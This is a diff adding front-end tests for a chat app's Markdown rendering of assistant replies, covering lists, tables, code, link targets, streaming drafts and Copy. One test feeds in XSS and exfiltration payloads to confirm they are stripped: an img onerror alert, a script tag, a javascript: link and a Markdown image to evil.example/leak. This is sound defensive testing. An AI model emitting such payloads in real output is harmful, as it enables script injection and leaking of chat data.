@@ -1600,3 +1600,91 @@ test("the old answer stays on screen if reloading fails after Stop", async () =>
   assert.match(page.threadText(), /answer A/);
   assert.doesNotMatch(page.threadText(), /half an answer/);
 });
+
+// ---- Markdown in replies ----
+async function openWithReply(content, question = "question A") {
+  const page = await boot();
+  page.db.messages[1][0].content = question;
+  page.db.messages[1][1].content = content;
+  await page.open("Chat A");
+  return page;
+}
+const replyBubble = (page) => page.$(".message.assistant .bubble");
+
+test("a reply renders Markdown headings, lists, tables and code", async () => {
+  const page = await openWithReply(
+    "## Plan\n\n- **one**\n- two\n\n| a | b |\n|---|---|\n| 1 | 2 |\n\n```js\nconst x = 1;\n```",
+  );
+  const bubble = replyBubble(page);
+
+  assert.equal(bubble.querySelector("h2").textContent, "Plan");
+  assert.equal(bubble.querySelectorAll("li").length, 2);
+  assert.equal(bubble.querySelector("strong").textContent, "one");
+  assert.ok(bubble.querySelector(".table-scroll table"));
+  assert.match(bubble.querySelector("pre code").textContent, /const x = 1;/);
+  assert.doesNotMatch(bubble.textContent, /##|\*\*|```/);
+});
+
+test("single line breaks in a reply are kept", async () => {
+  const page = await openWithReply("first line\nsecond line");
+  // Shown by `white-space: pre-wrap` on Markdown paragraphs.
+  assert.equal(replyBubble(page).querySelector(".markdown p").textContent, "first line\nsecond line");
+});
+
+test("a reply cannot inject HTML, script links or remote images", async () => {
+  const page = await openWithReply([
+    '<img src="https://evil.example/a" onerror="alert(1)"><script>alert(1)</script>',
+    "[click](javascript:alert(1))",
+    "![secret](https://evil.example/leak?d=chat)",
+  ].join("\n\n"));
+  const bubble = replyBubble(page);
+
+  assert.ok(bubble.querySelector(".markdown"));
+  assert.equal(bubble.querySelectorAll("img, script, iframe").length, 0);
+  assert.ok([...bubble.querySelectorAll("a")].every(
+    (a) => !/^javascript:/i.test(a.getAttribute("href") || ""),
+  ));
+  assert.match(bubble.textContent, /secret/);
+});
+
+test("links in a reply open in a new tab without access to the app", async () => {
+  const page = await openWithReply("[docs](https://example.com/docs)");
+  const link = replyBubble(page).querySelector("a");
+
+  assert.equal(link.getAttribute("href"), "https://example.com/docs");
+  assert.equal(link.target, "_blank");
+  assert.equal(link.rel, "noopener noreferrer");
+});
+
+test("a user message stays exactly as typed", async () => {
+  const page = await openWithReply("ok", "**not bold** <b>x</b>");
+  const bubble = page.$(".message.user .bubble");
+
+  assert.equal(bubble.textContent, "**not bold** <b>x</b>");
+  assert.equal(bubble.querySelectorAll("strong, b").length, 0);
+});
+
+test("a streaming reply and a stopped draft render Markdown", async () => {
+  const page = await openWithDraft({ content: "**draft bold**" });
+  assert.equal(page.$(".draft strong").textContent, "draft bold");
+
+  const request_id = await sendInChatA(page);
+  page.socket.serverSend({
+    type: "chunk", conversation_id: 1, request_id,
+    content: "**live** and\n\n```\nunfinished", offset: 0,
+  });
+  const live = page.$$(".message.assistant .bubble").at(-1);
+  assert.equal(live.querySelector("strong").textContent, "live");
+});
+
+test("Copy keeps the original Markdown", async () => {
+  const written = [];
+  Object.defineProperty(navigator, "clipboard", {
+    configurable: true, value: { writeText: async (text) => written.push(text) },
+  });
+  const page = await openWithReply("**bold**");
+  page.click(page.$$(".message.assistant .action").find((b) => b.textContent.includes("Copy")));
+  await tick();
+
+  assert.deepEqual(written, ["**bold**"]);
+});
